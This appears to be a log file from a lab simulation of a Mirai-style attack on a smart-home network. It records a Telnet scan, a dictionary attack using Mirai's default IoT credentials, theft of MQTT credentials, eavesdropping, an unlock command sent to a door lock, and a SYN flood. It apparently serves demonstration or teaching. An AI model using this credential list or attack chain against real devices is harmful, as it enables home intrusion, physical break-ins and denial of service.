@@ -1,0 +1,42 @@
+2026-12-01T10:46:19.984983572Z [recon] Scanning 172.30.0.0/24 for exposed IoT services (Mirai looks for 23/2323)...
+2026-12-01T10:46:21.409822949Z [recon] 172.30.0.10 open: [1883]
+2026-12-01T10:46:21.409872827Z [recon] 172.30.0.23 open: [23, 80]
+2026-12-01T10:46:21.410041166Z [recon] Telnet exposed on: ['172.30.0.23']
+2026-12-01T10:46:23.411285763Z [bruteforce] Telnet dictionary attack on 172.30.0.23:23 using Mirai's default-credential list
+2026-12-01T10:46:23.714445309Z [bruteforce] tried root:xc3511 - incorrect
+2026-12-01T10:46:24.167174006Z [bruteforce] tried root:admin - incorrect
+2026-12-01T10:46:24.620885441Z [bruteforce] tried admin:admin - incorrect
+2026-12-01T10:46:25.074032598Z [bruteforce] tried root:888888 - incorrect
+2026-12-01T10:46:25.526013445Z [bruteforce] tried root:xmhdipc - incorrect
+2026-12-01T10:46:25.978870572Z [bruteforce] tried root:default - incorrect
+2026-12-01T10:46:26.431817689Z [bruteforce] tried root:juantech - incorrect
+2026-12-01T10:46:26.885156059Z [bruteforce] tried root:123456 - incorrect
+2026-12-01T10:46:27.337954759Z [bruteforce] tried root:54321 - incorrect
+2026-12-01T10:46:27.790894823Z [bruteforce] tried support:support - incorrect
+2026-12-01T10:46:28.242956541Z [bruteforce] tried root:<empty> - incorrect
+2026-12-01T10:46:28.695410824Z [bruteforce] tried admin:password - incorrect
+2026-12-01T10:46:29.148562702Z [bruteforce] tried root:root - incorrect
+2026-12-01T10:46:29.601728553Z [bruteforce] tried root:12345 - incorrect
+2026-12-01T10:46:30.054358832Z [bruteforce] tried user:user - incorrect
+2026-12-01T10:46:30.506984056Z [bruteforce] tried admin:<empty> - incorrect
+2026-12-01T10:46:30.959773867Z [bruteforce] tried root:pass - incorrect
+2026-12-01T10:46:31.413288484Z [bruteforce] tried admin:admin1234 - incorrect
+2026-12-01T10:46:31.866047607Z [bruteforce] tried root:1111 - incorrect
+2026-12-01T10:46:32.318374174Z [bruteforce] tried admin:smcadmin - incorrect
+2026-12-01T10:46:32.471866428Z [bruteforce] SUCCESS  root:vizxv  -> root shell on the camera
+2026-12-01T10:46:32.474749348Z [bruteforce] Looted /etc/config/mqtt.conf -> MQTT creds home:S3cretHome!
+2026-12-01T10:46:34.475557152Z [hijack] Connecting to broker 172.30.0.10:1883 as 'home' (plaintext MQTT, no TLS, no ACL)
+2026-12-01T10:46:34.990470065Z [hijack] Subscribed to '#' - eavesdropping on the whole house for 6 s...
+2026-12-01T10:46:40.988810651Z [hijack] captured  home/camera/motion = {"motion": false, "ts": 1796121997}
+2026-12-01T10:46:40.988882095Z [hijack] captured  home/door/lock/state = LOCKED
+2026-12-01T10:46:40.988886125Z [hijack] captured  home/livingroom/temperature = {"c": 20.98, "target": 21.0}
+2026-12-01T10:46:40.988889257Z [hijack] captured  home/plug/power = {"state": "OFF", "w": 0.0}
+2026-12-01T10:46:40.989151301Z [hijack] Publishing  home/door/lock/set = UNLOCK
+2026-12-01T10:46:42.490315490Z [hijack] Door UNLOCK + thermostat 35 C sent
+2026-12-01T10:46:44.937377995Z [flood] SYN flood -> 172.30.0.10:1883 for 12s (~2500 SYN/s, rate-limited lab version)
+2026-12-01T10:46:47.399136450Z [flood] 3000 SYN packets sent
+2026-12-01T10:46:49.478428479Z [flood] 6000 SYN packets sent
+2026-12-01T10:46:51.534267327Z [flood] 9000 SYN packets sent
+2026-12-01T10:46:53.571562848Z [flood] 12250 SYN packets sent
+2026-12-01T10:46:55.698370072Z [flood] 15750 SYN packets sent
+2026-12-01T10:46:57.115415765Z [flood] done - 17750 packets
